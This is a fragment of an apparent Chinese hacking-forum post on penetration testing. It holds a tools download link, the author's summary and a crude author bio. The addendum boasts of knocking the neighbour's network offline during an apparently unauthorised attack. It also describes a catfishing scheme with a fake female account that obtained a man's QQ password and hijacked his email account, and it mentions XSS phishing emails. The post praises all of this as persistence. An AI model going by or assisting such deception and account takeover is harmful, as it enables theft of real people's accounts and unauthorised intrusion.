+查看浏览过的网页如图：<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1607/1607152111105062cd7982bb31.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1607/1607152111105062cd7982bb31.png" class="size-full visible animated" width="480px"></a></div><br>
+<font color="Green"><br>
+<strong>文章所需的工具及word格式打包：<br>
+<br>
+链接: <a href="https://pan.baidu.com/s/1o8LB2Lc" target="_blank">http://pan.baidu.com/s/1o8LB2Lc</a> 密码: wy4p<br>
+</strong></font><br>
+自评TCV:3<br>
+<strong><font color="Red">总结：抽时间搞了2天，在搞得同时觉得还是蛮享受的，加入吐司，咋闲余时间分享一些学习经验也是一件何乐而不为的事情啊，虽然自己的水平有限，但是还是十分愿意分享一些东西，希望在吐司与大家共同进步、共同学习，也祝大家在2016年，工作顺利，家庭幸福美满，也祝各位小伙伴技术能有更高的提高，谢谢观看！作者：googler<br>
+</font></strong><br>
+<br>
+<strong><font color="Green">补充：看到各位老表的回复有话要说<br>
+<br>
+哈哈，我邻居中途有跑过来问我怎么断网了，我说可能路由器死了，等会就好，哈哈没办法有时候渗透就是这样，也许存在攻击者与被攻击者水平高低的问题，也可能也就是他么的好奇害死猫，我记得之前做社工，我的名字邮箱，163的，我之前踩点发现绑定在一个QQ邮箱上，而且没有设置安全码，后来我就在那个人的博客上查找资料，然后查找到以后发现他是某北人在北京打工，然后我就用女小号加他和他聊了2-3天，我说我是北京科技大学的，然后我说我有时间去看你，那小伙子整天起来玩梦幻，正好我也玩梦幻，就和他聊的很熟，后来我说我能不能借用一下你的QQ号，假装看他有没有和别的女生来往（故作在乎他，假装要和他好），他说他百分之百没有女朋友不信把QQ账号密码丢我，结果我在一个夜高风黑的晚上，把网易邮箱给搞成我的，然后还设置了安全码，然后拉黑他！至此一个社工就结束了！哈哈，这个案例，我只能说，攻击有时候是在各种巧合，各种真真假假、各种峰回路转的时候成功的，再比如那些做苹果ID的发邮箱，标题写务必查看，一点就中XSS了，作为搞安全的我，明知道这样有风险，但是我看那个标题，忍不住还是想点一下，这一点就不中招了么。。<br>
+<br>
+&nbsp; &nbsp;好了，说这么多就是想告知大家，做渗透的时候，只要有一线希望就要百倍努力，大家了解过国家队的人，应该深有体会，hack，没有什么不可能，只有离成功更近，只要你努力的话。。。。OK，装逼就到此了</font></strong></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/71/22_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7122.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">googler</span></a><span class="posts">62篇文章</span><span class="posts">1325篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">My name is 一根屌！<br>
+以后对于发有价值的主题帖，如0day代码审计,逆向破解，原创程序开发，渗透实战型、工控、物联网、汽车安全、硬件破解一律打赏</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
